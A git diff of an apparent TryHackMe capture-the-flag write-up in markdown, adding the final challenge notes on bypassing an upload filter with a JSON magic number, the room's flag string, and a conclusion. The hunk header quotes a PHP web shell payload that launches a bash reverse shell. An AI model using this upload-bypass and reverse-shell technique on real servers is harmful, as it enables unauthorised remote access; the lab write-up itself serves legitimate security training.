@@ -72,3 +72,11 @@ Create a php-remote-shell using `AAAAAA <?php exec("/bin/bash -c 'bash -i >& /de
 
 # Challenge
 ## Hack the machine and grab the flag from /var/www/
+There is a complete walkthrough in the hints of the THM-task. 
+That being said: I ended up using zap for this instead of BurpSuite because I find it easier to intercept scripts and editing them using zap. But as long as you are able to upload a file with a magic-number of a json file you should be able to get a remote shell running.
+
+**THM{NzRlYTUwNTIzODMwMWZhMzBiY2JlZWU2}**
+
+# Conclusion
+## Room completed, and hosts file reverted!
+**No answer needed**
